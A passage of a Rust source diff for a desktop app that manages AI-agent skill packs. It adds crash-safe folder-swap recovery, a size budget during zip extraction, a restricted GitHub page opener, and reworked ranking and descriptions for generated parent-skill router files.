+/// A pack gets its new version in two moves, and is nowhere in between. This note, left before
+/// the first move, lets the next start finish the job if the app is closed right there.
+struct SwapNote {
+    note: PathBuf,
+    live: PathBuf,
+}
+
+fn swap_notes_dir(root: &Path) -> PathBuf {
+    private_state_dir(root).join("folder-swaps")
+}
+
+impl SwapNote {
+    fn leave(root: &Path, live: &Path, aside: &Path) -> Result<Self, String> {
+        let folder = swap_notes_dir(root);
+        let note = folder.join(format!(
+            "{}.json",
+            stable_id("swap", &live.to_string_lossy())
+        ));
+        fs::create_dir_all(&folder)
+            .and_then(|_| {
+                // On the disk before anything moves, or a power cut leaves no trace of the move.
+                let mut file = fs::File::create(&note)?;
+                file.write_all(
+                    serde_json::json!({ "live": live, "aside": aside })
+                        .to_string()
+                        .as_bytes(),
+                )?;
+                file.sync_all()
+            })
+            .map_err(|error| format!("无法记录来源替换：{error}"))?;
+        Ok(Self {
+            note,
+            live: live.to_path_buf(),
+        })
+    }
+}
+
+impl Drop for SwapNote {
+    fn drop(&mut self) {
+        // Still nowhere: neither the new version nor the old one could be put in place.
+        if self.live.exists() {
+            let _ = fs::remove_file(&self.note);
+        }
+    }
+}
+
+/// Puts back every pack whose replacement was cut off between its two moves. Called with the
+/// write lock held, before anything can scan the library and miss a pack.
+fn recover_interrupted_swaps(root: &Path) -> Result<(), String> {
+    let real = |path: &Path| path.canonicalize().ok();
+    for entry in fs::read_dir(swap_notes_dir(root))
+        .into_iter()
+        .flatten()
+        .flatten()
+    {
+        let note = read_json(&entry.path()).unwrap_or_default();
+        let path = |key: &str| note.get(key).and_then(Value::as_str).map(PathBuf::from);
+        // A note cut off while it was written: nothing had moved yet.
+        if let (Some(live), Some(aside)) = (path("live"), path("aside")) {
+            // Callers pass `\\?\` paths too, so the real folders are compared.
+            let ours = live.parent().and_then(real) == real(&managed_sources_dir(root))
+                && real(&aside)
+                    .zip(real(&private_state_dir(root)))
+                    .is_some_and(|(aside, state)| aside.starts_with(state));
+            if ours && live.exists() {
+                // Both moves were made. What was recorded may still describe the old version.
+                let connection = open_index_database(root)?;
+                let shown = strip_extended_length_prefix(&live.to_string_lossy());
+                if let Some(id) = source_id_for_path(&connection, Path::new(&shown))? {
+                    match security_scan::scan_source_tree(&live) {
+                        Ok(report) => record_scan_report(&connection, &id, &report)?,
+                        Err(_) => source_governance::record_failed_scan(&connection, &id)?,
+                    }
+                }
+            } else if ours {
+                move_directory(&aside, &live).map_err(|error| {
+                    format!("上次更新中断，技能包还没能放回 {}：{error}", live.display())
+                })?;
+            } else if aside.exists() {
+                continue;
+            }
+        }
+        let _ = fs::remove_file(entry.path());
+    }
+    Ok(())
+}
+
 fn install_snapshot(
     root: &Path,
     connection: &Connection,
@@ -14610,6 +14743,7 @@ fn install_snapshot(
     fs::create_dir_all(&backup_root)
         .map_err(|error| format!("无法创建快照刷新备份目录：{error}"))?;
     let backup_path = backup_root.join(format!("{safe_folder_name}-{timestamp}"));
+    let _note = SwapNote::leave(root, target_path, &backup_path)?;
     if let Err(error) = move_directory(target_path, &backup_path) {
         return Err(format!("无法备份现有来源副本：{error}"));
     }
@@ -15217,6 +15351,7 @@ fn promote_staged_source_import_in_connection(
         security_status: "not-run".to_string(),
         security_scanned_files: 0,
         security_findings: Vec::new(),
+        security_unscanned: Vec::new(),
         security_review_confirmed: false,
     };
 
@@ -15262,6 +15397,7 @@ fn promote_staged_source_import_in_connection(
         promotion.security_status = security.status.clone();
         promotion.security_scanned_files = security.scanned_files;
         promotion.security_findings = security.findings.clone();
+        promotion.security_unscanned = security.unscanned_executables.clone();
         let content_review_required = matches!(security.status.as_str(), "review" | "warn")
             || (!security.findings.is_empty() && security.status == "blocked");
         if content_review_required && security_review_confirmed {
@@ -15525,6 +15661,7 @@ fn write_source_import_promotion_report(
             connection,
             &source_id,
             &promotion.security_findings,
+            &promotion.security_unscanned,
         )?;
     }
     let ai_tool_sync = promotion.real_write_scope.contains("agent-links")
@@ -16201,7 +16338,7 @@ fn inspect_package_archive(path: &Path) -> Result<PackageArchiveInspection, Stri
                 blocking_checks.push(format!("包内文件数量超过 {} 个。", SOURCE_IMPORT_MAX_FILES));
                 break;
             }
-            if uncompressed_bytes > 80 * 1024 * 1024 {
+            if uncompressed_bytes > PACKAGE_MAX_BYTES {
                 blocking_checks.push("包内未压缩体积超过 80 MB。".to_string());
                 break;
             }
@@ -16238,6 +16375,8 @@ fn inspect_package_archive(path: &Path) -> Result<PackageArchiveInspection, Stri
     })
 }
 
+const PACKAGE_MAX_BYTES: u64 = 80 * 1024 * 1024;
+
 fn extract_package_archive_filtered(path: &Path, destination: &Path) -> Result<(), String> {
     fs::create_dir_all(destination).map_err(|error| {
         format!(
@@ -16250,6 +16389,8 @@ fn extract_package_archive_filtered(path: &Path, destination: &Path) -> Result<(
         .map_err(|error| format!("Cannot open package archive {}: {}", path.display(), error))?;
     let mut archive = ZipArchive::new(file)
         .map_err(|error| format!("Cannot read package archive {}: {}", path.display(), error))?;
+    // The sizes checked before are what the archive says about itself.
+    let mut budget = PACKAGE_MAX_BYTES;
 
     for index in 0..archive.len() {
         let mut entry = archive
@@ -16297,13 +16438,17 @@ fn extract_package_archive_filtered(path: &Path, destination: &Path) -> Result<(
                 error
             )
         })?;
-        io::copy(&mut entry, &mut output_file).map_err(|error| {
-            format!(
-                "Cannot write package staging file {}: {}",
-                output_path.display(),
-                error
-            )
-        })?;
+        let written =
+            io::copy(&mut (&mut entry).take(budget + 1), &mut output_file).map_err(|error| {
+                format!(
+                    "Cannot write package staging file {}: {}",
+                    output_path.display(),
+                    error
+                )
+            })?;
+        budget = budget
+            .checked_sub(written)
+            .ok_or("包内未压缩体积超过 80 MB。")?;
     }
     Ok(())
 }
@@ -16629,6 +16774,23 @@ fn parse_github_repo(input: &str) -> Option<(String, String)> {
     }
 
     Some((owner.to_string(), repo.to_string()))
+}
+
+/// The address of a repository's page, rebuilt from owner and name: nothing else of `url` is kept.
+fn github_repository_page(url: &str) -> Option<String> {
+    let identity = source_identity::canonical_github_identity(url)?;
+    Some(format!("https://github.com/{identity}"))
+}
+
+/// Opens a pack's GitHub page in the system browser. The interface itself may open only the few
+/// addresses in its capability list, so this takes `owner/repo` and no other address.
+#[tauri::command]
+fn open_github_repository(app: tauri::AppHandle, url: String) -> Result<(), String> {
+    use tauri_plugin_opener::OpenerExt;
+    let page = github_repository_page(&url).ok_or("这个来源没有 GitHub 仓库地址。")?;
+    app.opener()
+        .open_url(page, None::<&str>)
+        .map_err(|error| format!("无法打开浏览器：{error}"))
 }
 
 fn hydrate_source_urls_from_git(root: &Path, sources: &mut [SourceCard]) {
@@ -17057,10 +17219,11 @@ fn insert_source_popularity_history(
     Ok(())
 }
 
+#[cfg(test)]
 fn read_indexed_audit_events(connection: &Connection) -> Result<Vec<AuditEventCard>, String> {
     let mut statement = connection
         .prepare(
-            "SELECT id, event_type, summary, detail_json, created_at
+            "SELECT event_type
             FROM audit_events
             ORDER BY CAST(created_at AS INTEGER) DESC
             LIMIT 20",
@@ -17070,11 +17233,7 @@ fn read_indexed_audit_events(connection: &Connection) -> Result<Vec<AuditEventCa
     let rows = statement
         .query_map([], |row| {
             Ok(AuditEventCard {
-                id: row.get(0)?,
-                event_type: row.get(1)?,
-                summary: row.get(2)?,
-                detail_json: row.get(3)?,
-                created_at: row.get(4)?,
+                event_type: row.get(0)?,
             })
         })
         .map_err(|error| format!("Cannot read audit events: {}", error))?;
@@ -19130,7 +19289,7 @@ fn agent_adapter_catalog() -> Vec<AgentAdapterCard> {
             "hermes",
             "Hermes Agent",
             "Hermes",
-            "~\\.hermes\\skills",
+            "~\\AppData\\Local\\hermes\\skills",
             "global",
         ),
         agent_adapter(
@@ -20593,6 +20752,9 @@ fn scan_source_tree_skills(
     }
 
     let mut found = Vec::new();
+    // The other folders a skill already found is also kept in, by where it is in `found`.
+    let mut found_at: HashMap<String, usize> = HashMap::new();
+    let mut other_copies: Vec<Vec<PathBuf>> = Vec::new();
     for source in sources {
         if source.name.eq_ignore_ascii_case(ROUTER_HUB_FOLDER) {
             continue;
@@ -20619,22 +20781,33 @@ fn scan_source_tree_skills(
                 })
                 .unwrap_or_else(|| source.name.clone());
             let identity_key = source_skill_identity_key(&source.name, &name);
-            if !known_identity_keys.insert(identity_key) {
+            if let Some(&index) = found_at.get(&identity_key) {
+                other_copies[index].push(skill_dir);
                 continue;
             }
+            if !known_identity_keys.insert(identity_key.clone()) {
+                continue;
+            }
+            found_at.insert(identity_key, found.len());
             found.push((source, skill_dir, name));
+            other_copies.push(Vec::new());
         }
     }
 
-    // Reserve every name a child already holds before any new child is named.
+    // Reserve every name a child already holds before any new child is named. The index may
+    // have known the skill by another of its copies.
     let pinned = found
         .iter()
-        .map(|(_, skill_dir, _)| {
-            pinned_names
-                .get(&child_path_key(&source_tree_relative_path(
-                    sources_dir,
-                    skill_dir,
-                )))
+        .zip(&other_copies)
+        .map(|((_, skill_dir, _), others)| {
+            std::iter::once(skill_dir)
+                .chain(others)
+                .find_map(|dir| {
+                    pinned_names.get(&child_path_key(&source_tree_relative_path(
+                        sources_dir,
+                        dir,
+                    )))
+                })
                 .filter(|name| used_folder_names.insert(name.to_lowercase()))
                 .cloned()
         })
@@ -20705,43 +20878,17 @@ fn scan_source_tree_skills(
     skills
 }
 
+/// The folders of every skill in a pack, a skill's best copy before its others.
 fn collect_skill_dirs_from_source(source_path: &Path) -> Vec<PathBuf> {
-    let mut result = Vec::new();
-    let mut stack = vec![(source_path.to_path_buf(), 0usize)];
-    let mut visited = 0usize;
-
-    while let Some((directory, depth)) = stack.pop() {
-        if visited >= 3_500 || depth > 10 {
-            continue;
-        }
-        visited += 1;
-
-        let Ok(entries) = fs::read_dir(&directory) else {
-            continue;
-        };
-        let mut has_skill_md = false;
-        for entry in entries.flatten() {
-            let file_name = entry.file_name().to_string_lossy().to_string();
-            let Ok(file_type) = entry.file_type() else {
-                continue;
-            };
-
-            if file_type.is_dir() {
-                if !should_skip_import_scan_dir(&file_name) && file_name != ROUTER_HUB_FOLDER {
-                    stack.push((entry.path(), depth + 1));
-                }
-            } else if file_type.is_file() && file_name.eq_ignore_ascii_case("SKILL.md") {
-                has_skill_md = true;
-            }
-        }
-
-        if has_skill_md {
-            result.push(directory);
-        }
-    }
-
-    result.sort_by_key(|path| path.display().to_string().to_lowercase());
-    result
+    let mut files = active_catalog::pack_skill_files(source_path);
+    files.sort_by_cached_key(|file| {
+        let relative = file.strip_prefix(source_path).unwrap_or(file);
+        skill_copy_rank(&relative.to_string_lossy().replace('\\', "/"))
+    });
+    files
+        .iter()
+        .filter_map(|file| file.parent().map(Path::to_path_buf))
+        .collect()
 }
 
 fn source_skill_identity_key(source: &str, name: &str) -> String {
@@ -21032,6 +21179,51 @@ fn router_hub_skill_name(collection: &str) -> String {
     }
 }
 
+/// The packs the app knows, each with one sentence on what it is for (also shown in the app).
+fn known_pack_summary(collection: &str) -> Option<&'static str> {
+    static KNOWN: OnceLock<HashMap<String, HashMap<String, String>>> = OnceLock::new();
+    KNOWN
+        .get_or_init(|| {
+            serde_json::from_str(include_str!("../../src/skillSummaries/zh.json"))
+                .unwrap_or_default()
+        })
+        .get(&collection.to_lowercase())?
+        .get("")
+        .map(String::as_str)
+}
+
+/// The one line an AI tool reads before it opens a parent. It has to tell this pack from the
+/// others: what it is for, then what is in it. The tools keep all these lines in one list of
+/// about 8,000 characters and drop entries beyond that, so each stays short.
+fn router_description(collection: &str, children: &[RouterChildLink]) -> String {
+    const LIMIT: usize = 100;
+    let mut seen = BTreeSet::new();
+    let names = children
+        .iter()
+        .filter(|child| seen.insert(normalize_skill_lookup(&child.name)))
+        .map(|child| child.name.as_str())
+        .collect::<Vec<_>>();
+    let about = match (known_pack_summary(collection), children) {
+        (Some(known), _) => known.to_string(),
+        (None, [only]) => router_child_summary(&only.name, &only.description),
+        (None, _) => router_capability_summary(children),
+    };
+    let mut line = format!("◈ 父 · {} 个子项 · {}", names.len(), about);
+    if line.chars().count() > LIMIT {
+        line = line.chars().take(LIMIT - 1).collect::<String>() + "…";
+    }
+    if names.len() > 1 {
+        for (index, name) in names.iter().enumerate() {
+            let part = format!("{}{name}", if index == 0 { "。含 " } else { "、" });
+            if line.chars().count() + part.chars().count() > LIMIT {
+                break;
+            }
+            line.push_str(&part);
+        }
+    }
+    line
+}
+
 /// Compose the body of a generated router-hub SKILL.md.
 ///
 /// Child references are absolute paths. See [`RouterChildLink`] for why a
@@ -21039,6 +21231,7 @@ fn router_hub_skill_name(collection: &str) -> String {
 fn build_router_hub_skill_md(
     collection: &str,
     router_name: &str,
+    file: &Path,
     children: &[RouterChildLink],
 ) -> String {
     // A source may ship two children declaring the same `name:` (for example a
@@ -21054,7 +21247,7 @@ fn build_router_hub_skill_md(
 
     let mut child_lines = String::new();
     for child in children {
-        let summary = localized_router_child_summary(&child.name, &child.description);
+        let summary = router_child_summary(&child.name, &child.description);
         let ambiguous = name_counts
             .get(&normalize_skill_lookup(&child.name))
             .copied()
@@ -21080,16 +21273,7 @@ fn build_router_hub_skill_md(
             CHILD_SKILL_MARKER, label, summary, child.absolute_path
         ));
     }
-    let capability_summary = router_capability_summary(children);
-    let capability_count = children
-        .iter()
-        .map(|child| normalize_skill_lookup(&child.name))
-        .collect::<BTreeSet<_>>()
-        .len();
-    let description = format!(
-        "◈ 父 · {} 个子项 · {}",
-        capability_count, capability_summary
-    );
+    let description = router_description(collection, children);
     // Keep the machine marker in an HTML comment instead of visible frontmatter.
     // Agent hosts still identify the generated parent deterministically, while
     // users see the concise `父 Skill` label in their Skill picker.
@@ -21101,7 +21285,8 @@ fn build_router_hub_skill_md(
         <!-- {marker} -->\n\n\
         # ◈ 父 Skill · {collection}\n\n\
         > 这是 AI SkillHub 生成的稳定父入口。Agent 只需识别这个入口，子 Skill 由父 Skill 在自己的来源目录内选择和加载。\n\n\
-        - 管理来源：`{collection}`\n\n\
+        - 管理来源：`{collection}`\n\
+        - 本文件：`{file}`。对话变长后如果下面的清单不完整，先重新打开本文件再选择。\n\n\
         父路由生成在作者仓库之外，因此 GitHub 更新不会覆盖标记、子 Skill 清单或隔离规则。\n\n\
         类型：AI SkillHub 管理的父 Skill；下方 {child_marker} 表示来源内的功能型子 Skill。\n\n\
         路由规则：\n\
@@ -21121,37 +21306,10 @@ fn build_router_hub_skill_md(
         marker = ROUTER_HUB_MARKER,
         child_marker = CHILD_SKILL_MARKER,
         collection = collection,
+        file = file.to_string_lossy().replace('\\', "/"),
         children = child_lines,
         parent_section = original_parent_section(collection, children),
     )
-}
-
-/// How strongly a copy's location says it is the author's main one.
-fn router_child_location_rank(relative_path: &str) -> (u8, u8) {
-    let location = format!("/{}", relative_path.to_lowercase());
-    const PREFERRED: &[&str] = &[
-        "/.claude/skills/",
-        "/skills/",
-        "/dist/codex/skills/",
-        "/dist/claude/skills/",
-        "/dist/openclaw/skills/",
-        "/.agents/skills/",
-    ];
-    let preferred = PREFERRED
-        .iter()
-        .position(|fragment| location.contains(fragment))
-        .map_or(50, |index| index as u8 + 1);
-    let tie_breaker = match () {
-        _ if location.starts_with("/.skillhub-extracted/") => 20,
-        _ if location.starts_with("/skills/") => 0,
-        _ if location.starts_with("/.claude/skills/") => 1,
-        _ if location.starts_with("/.agents/skills/") => 2,
-        _ if location.starts_with("/dist/codex/skills/") => 3,
-        _ if location.starts_with("/dist/claude/skills/") => 4,
-        _ if location.starts_with("/dist/openclaw/skills/") => 5,
-        _ => 10u8.saturating_add(relative_path.split('/').count().min(200) as u8),
-    };
-    (preferred, tie_breaker)
 }
 
 /// A pack whose own skill carries the pack's name: that skill is the parent's own
@@ -21159,15 +21317,10 @@ fn router_child_location_rank(relative_path: &str) -> (u8, u8) {
 fn original_parent_section(collection: &str, children: &[RouterChildLink]) -> String {
     const LIMIT: usize = 16_000;
     let key = normalize_skill_lookup(collection);
+    // Copies of one skill come best first.
     let Some(parent) = children
         .iter()
-        .filter(|child| normalize_skill_lookup(&child.name) == key)
-        .min_by_key(|child| {
-            (
-                router_child_location_rank(&child.relative_path),
-                child.relative_path.to_lowercase(),
-            )
-        })
+        .find(|child| normalize_skill_lookup(&child.name) == key)
     else {
         return String::new();
     };
@@ -21202,11 +21355,10 @@ fn yaml_double_quoted(value: &str) -> String {
     value.replace('\\', "\\\\").replace('"', "\\\"")
 }
 
-/// What a child skill is for. The parent's line and the child's line read one table, so
-/// they cannot disagree. `localizedDescriptions.ts` holds the same words for the app.
+/// What kind of work a child skill is for. `localizedDescriptions.ts` holds the same table
+/// for the app.
 struct RouterCapability {
     label: &'static str,
-    summary: &'static str,
     keywords: &'static [&'static str],
 }
 
@@ -21217,7 +21369,6 @@ struct RouterCapability {
 const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     RouterCapability {
         label: "科研绘图",
-        summary: "用于科研图表的规划、生成、编辑与质量优化",
         keywords: &[
             "figure*",
             "plot*",
@@ -21234,7 +21385,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "参考文献",
-        summary: "用于引用、参考文献与证据的核验和整理",
         keywords: &[
             "citation*",
             "cite",
@@ -21249,7 +21399,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "论文审查",
-        summary: "用于论文评审、修改建议与审稿回复",
         keywords: &[
             "reviewer*",
             "rebuttal*",
@@ -21264,7 +21413,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "论文撰写与润色",
-        summary: "用于科研论文的写作、润色与结构优化",
         keywords: &[
             "paper",
             "papers",
@@ -21281,7 +21429,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "文献检索与综述",
-        summary: "用于文献检索、研究分析与综述整理",
         keywords: &[
             "literature",
             "research*",
@@ -21296,7 +21443,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "安全审计",
-        summary: "用于安全检查、风险分析与修复建议",
         keywords: &[
             "security",
             "secure",
@@ -21308,7 +21454,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "网页与浏览器自动化",
-        summary: "用于网页浏览、信息提取与浏览器自动化",
         keywords: &[
             "browser*",
             "web",
@@ -21323,7 +21468,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "演示文稿",
-        summary: "用于演示文稿的规划、制作与视觉优化",
         keywords: &[
             "slide*",
             "presentation*",
@@ -21338,7 +21482,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "文档处理",
-        summary: "用于文档解析、格式转换与内容提取",
         keywords: &[
             "pdf",
             "pdfs",
@@ -21351,7 +21494,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "数据分析",
-        summary: "用于数据检索、处理、分析与结果解释",
         keywords: &[
             "database*",
             "dataset*",
@@ -21368,7 +21510,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "图像设计",
-        summary: "用于图像生成、编辑与视觉内容制作",
         keywords: &[
             "image",
             "images",
@@ -21383,7 +21524,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "界面设计",
-        summary: "用于界面设计、前端实现与体验优化",
         keywords: &[
             "ui",
             "ux",
@@ -21402,7 +21542,6 @@ const ROUTER_CAPABILITIES: &[RouterCapability] = &[
     },
     RouterCapability {
         label: "代码工程",
-        summary: "用于代码实现、调试、测试与工程质量改进",
         keywords: &[
             "code",
             "codes",
@@ -21543,7 +21682,9 @@ fn router_capability_summary(children: &[RouterChildLink]) -> String {
     labels.into_iter().take(5).collect::<Vec<_>>().join("、")
 }
 
-fn localized_router_child_summary(name: &str, description: &str) -> String {
+/// What a parent says about one child: its author's own words, because one shared sentence
+/// for a whole category leaves an AI tool nothing to choose by.
+fn router_child_summary(name: &str, description: &str) -> String {
     const LIMIT: usize = 160;
     let description = description.trim();
     if description
@@ -21553,9 +21694,6 @@ fn localized_router_child_summary(name: &str, description: &str) -> String {
         return description
             .trim_end_matches(['。', '；', ';', '.'])
             .to_string();
-    }
-    if let Some(index) = router_capability(name, description) {
-        return ROUTER_CAPABILITIES[index].summary.to_string();
     }
     let sentence = router_first_sentence(description)
         .split_whitespace()
@@ -21663,7 +21801,10 @@ fn sync_skill_conflict_dispatchers_for_skills(
             let Ok(existing) = fs::read_to_string(&skill_md) else {
                 continue;
             };
-            if !existing.contains(CONFLICT_DISPATCHER_MARKER) {
+            // A parent may quote the marker from the skill it describes.
+            if !existing.contains(CONFLICT_DISPATCHER_MARKER)
+                || existing.contains(ROUTER_HUB_MARKER)
+            {
                 continue;
             }
             fs::remove_file(&skill_md).map_err(|error| {
@@ -21752,6 +21893,8 @@ fn check_router_hub_description_quoting(skill_md_path: &Path) -> Option<RouterHu
 #[derive(Debug, Clone)]
 struct RouterChildLink {
     name: String,
+    /// The name the library knows the skill by, which `name` may have to leave out.
+    library_name: String,
     absolute_path: String,
     relative_path: String,
     description: String,
@@ -21760,30 +21903,58 @@ struct RouterChildLink {
     source_bytes: Option<Vec<u8>>,
 }
 
+/// A copy for a tool SkillHub cannot deliver to.
+const OTHER_TOOL_VARIANT: &str = "其他工具";
+
+/// Which AI tool a copy was made for, from the folder its author keeps it in. A hidden
+/// folder, or one below `dist`, is always one tool's packaging.
 fn router_child_host_variant(relative_path: &str) -> &'static str {
-    let normalized = format!("/{}/", relative_path.to_ascii_lowercase().trim_matches('/'));
-    if normalized.contains("/.claude/") || normalized.contains("/dist/claude/") {
-        "Claude"
-    } else if normalized.contains("/.codex/") || normalized.contains("/dist/codex/") {
-        "Codex"
-    } else if normalized.contains("/.agents/") || normalized.contains("/dist/agents/") {
-        "Agents"
-    } else if normalized.contains("/.gemini/") || normalized.contains("/dist/gemini/") {
-        "Gemini"
-    } else if normalized.contains("/dist/openclaw/") {
-        "OpenClaw"
-    } else {
-        "通用"
+    let lower = relative_path.to_ascii_lowercase();
+    let mut folders = lower.split('/').collect::<Vec<_>>();
+    folders.pop();
+    let mut previous = "";
+    for folder in folders {
+        let packaged = folder.starts_with('.') || previous == "dist";
+        previous = folder;
+        let tool = folder.trim_start_matches('.');
+        let tool = tool.strip_prefix("skills-").unwrap_or(tool);
+        let tool = tool
+            .strip_suffix("-skills")
+            .or_else(|| tool.strip_suffix("-plugin"))
+            .unwrap_or(tool);
+        match tool {
+            "claude" | "claude-code" => return "Claude",
+            "codex" => return "Codex",
+            "gemini" => return "Gemini",
+            "cursor" => return "Cursor",
+            "antigravity" => return "Antigravity",
+            "workbuddy" | "codebuddy" => return "WorkBuddy",
+            "agent" if packaged => return "Antigravity",
+            "agents" if packaged => return "Agents",
+            // Folders authors sort their own skills into, and SkillHub's unpacked zips.
+            "system" | "curated" | "experimental" | "skillhub-extracted" => {}
+            _ if packaged => return OTHER_TOOL_VARIANT,
+            _ => {}
+        }
     }
+    "通用"
 }
 
-fn router_child_canonical_priority(relative_path: &str) -> u8 {
-    match router_child_host_variant(relative_path) {
+/// Which of several copies of one skill stands for it: the one for every tool, then the
+/// one nearest the top of the repository. The library, the install preview and the parent
+/// entry all use this order, so they mean the same file.
+fn skill_copy_rank(relative_path: &str) -> (u8, usize, String) {
+    let tool = match router_child_host_variant(relative_path) {
         "通用" => 0,
-        "Agents" => 10,
-        "Claude" | "Codex" | "Gemini" => 20,
-        _ => 30,
-    }
+        "Agents" => 1,
+        OTHER_TOOL_VARIANT => 3,
+        _ => 2,
+    };
+    let folder = relative_path
+        .rsplit_once('/')
+        .map_or(String::new(), |(folder, _)| folder.to_lowercase());
+    let depth = folder.split('/').filter(|part| !part.is_empty()).count();
+    (tool, depth, folder)
 }
 
 /// Render a child's absolute `SKILL.md` path for a generated router file.
@@ -21813,6 +21984,7 @@ fn strip_extended_length_prefix(value: &str) -> String {
 struct RouterDiscovery {
     configured: HashMap<String, SourceConfig>,
     auto_discover: bool,
+    /// `SKILL.md` paths, and `source_skill_identity_key`s.
     disabled: HashSet<String>,
 }
 
@@ -21936,14 +22108,7 @@ impl RouterDiscovery {
                 .filter(|file| explicit_file_stays_inside(collection_dir, file))
                 .collect(),
             _ if !self.walks(folder) => Vec::new(),
-            _ => {
-                let native = active_catalog::native_skill_files(collection_dir);
-                if native.is_empty() {
-                    active_catalog::extracted_skill_files(collection_dir)
-                } else {
-                    native
-                }
-            }
+            _ => active_catalog::pack_skill_files(collection_dir),
         }
     }
 }
@@ -22050,14 +22215,6 @@ fn collect_child_skill_links_for_collection(
             .replace('\\', "/");
         // The walk does not follow links, so the path below the source is the real one.
         let absolute_path = format!("{collection_text}/{relative}");
-        // A child switched off leaves first: a same-name copy it would have stood in
-        // for stays callable.
-        if discovery
-            .disabled
-            .contains(&normalize_router_child_path(&absolute_path))
-        {
-            continue;
-        }
         let source_bytes = fs::read(&skill_md).ok();
         let text = source_bytes
             .as_deref()
@@ -22075,6 +22232,7 @@ fn collect_child_skill_links_for_collection(
         let description = manifest_line_value(&text, "description", 100).unwrap_or_default();
         links.push(RouterChildLink {
             name,
+            library_name: declared_skill_name(&text).unwrap_or(folder_name),
             absolute_path,
             relative_path: relative,
             description,
@@ -22082,23 +22240,26 @@ fn collect_child_skill_links_for_collection(
         });
     }
 
+    // The library shows a skill once, whatever copies its pack holds, so its one switch
+    // takes every copy out.
+    let identity = |link: &RouterChildLink| source_skill_identity_key(&folder, &link.library_name);
+    let off = links
+        .iter()
+        .filter(|link| {
+            let path = normalize_router_child_path(&link.absolute_path);
+            discovery.disabled.contains(&path) || discovery.disabled.contains(&identity(link))
+        })
+        .map(identity)
+        .collect::<HashSet<_>>();
+    links.retain(|link| !off.contains(&identity(link)));
+
     // Deterministic order so an unchanged tree regenerates a byte-identical
     // router and the `existing != body` short-circuit keeps holding.
-    links.sort_by(|left, right| {
-        normalize_skill_lookup(&left.name)
-            .cmp(&normalize_skill_lookup(&right.name))
-            .then_with(|| {
-                router_child_canonical_priority(&left.relative_path)
-                    .cmp(&router_child_canonical_priority(&right.relative_path))
-            })
-            // By folder, so a copy at the source's root comes before one further down.
-            .then_with(|| {
-                let folder = |path: &str| {
-                    path.rsplit_once('/')
-                        .map_or(String::new(), |(folder, _)| folder.to_lowercase())
-                };
-                folder(&left.relative_path).cmp(&folder(&right.relative_path))
-            })
+    links.sort_by_cached_key(|link| {
+        (
+            normalize_skill_lookup(&link.name),
+            skill_copy_rank(&link.relative_path),
+        )
     });
 
     // Repositories commonly ship byte-identical copies for several hosts.
@@ -22120,12 +22281,27 @@ fn collect_child_skill_links_for_collection(
             deduplicated.push(link);
         }
     }
+    // Next to a copy its tools can use, one for another tool is only noise.
+    let for_other_tool = |link: &RouterChildLink| {
+        router_child_host_variant(&link.relative_path) == OTHER_TOOL_VARIANT
+    };
+    let usable = deduplicated
+        .iter()
+        .filter(|link| !for_other_tool(link))
+        .map(|link| normalize_skill_lookup(&link.name))
+        .collect::<HashSet<_>>();
+    deduplicated.retain(|link| {
+        !for_other_tool(link) || !usable.contains(&normalize_skill_lookup(&link.name))
+    });
     deduplicated
 }
 
 /// Read just the `name:` field of a SKILL.md frontmatter.
 fn read_skill_name(skill_md_path: &Path) -> Option<String> {
-    let raw = fs::read_to_string(skill_md_path).ok()?;
+    declared_skill_name(&fs::read_to_string(skill_md_path).ok()?)
+}
+
+fn declared_skill_name(raw: &str) -> Option<String> {
     raw.lines()
         .find_map(|line| {
             line.strip_prefix("name:").map(|value| {
@@ -22293,7 +22469,12 @@ fn plan_or_write_router_hubs(
 
         let router_folder = routers_root.join(&router_name);
         let router_skill_md = router_folder.join("SKILL.md");
-        let body = build_router_hub_skill_md(&collection_name, &router_name, &child_links);
+        let body = build_router_hub_skill_md(
+            &collection_name,
+            &router_name,
+            &router_skill_md,
+            &child_links,
+        );
         let needs_write = if allow_write {
             match fs::read_to_string(&router_skill_md) {
                 Ok(existing) => existing != body,
@@ -22497,7 +22678,7 @@ async fn regenerate_router_hubs(commit: bool) -> Result<RouterHubReport, String>
 /// Developer-mode router preview. Commit stays gated by the legacy consent
 /// flag, so in practice this is a dry run (§2.2).
 fn regenerate_router_hubs_blocking(commit: bool) -> Result<RouterHubReport, String> {
-    let _write_guard = acquire_background_write_guard("父 Skill 路由重建")?;
+    let _write_guard = acquire_user_write_guard("父 Skill 路由重建")?;
     let root = resolve_legacy_root()?;
     let connection = open_index_database(&root)?;
     let consent = read_operator_consent(&connection).unwrap_or(OperatorConsentCard {
@@ -22781,7 +22962,12 @@ fn refresh_touched_parents(
             return Ok(false);
         }
         let router_skill_md = routers_root.join(&router_name).join("SKILL.md");
-        let body = build_router_hub_skill_md(&collection_name, &router_name, &child_links);
+        let body = build_router_hub_skill_md(
+            &collection_name,
+            &router_name,
+            &router_skill_md,
+            &child_links,
+        );
         if fs::read_to_string(&router_skill_md).ok().as_deref() != Some(body.as_str()) {
             write_generated_skill_safely(&router_skill_md, &body)?;
         }
@@ -22838,11 +23024,7 @@ fn snapshot_delivery_evidence(connection: &Connection) -> skill_delivery::Eviden
                 .flatten()
                 .any(|entry| shared_skill_catalog::is_managed_entry(&entry.path()))
         });
-    let claude_root = std::env::var("CLAUDE_CONFIG_DIR")
-        .ok()
-        .filter(|value| !value.trim().is_empty())
-        .map(|value| expand_delivery_environment_path(&value))
-        .unwrap_or_else(|| home.join(".claude"));
+    let claude_root = claude_config_root(&home);
     let legacy = home.join(".codex").join("skills");
     let state = |id: &'static str, path: PathBuf, detected: bool| AgentDeliveryRecipientState {
         id,
@@ -23113,7 +23295,9 @@ fn apply_target_changes(
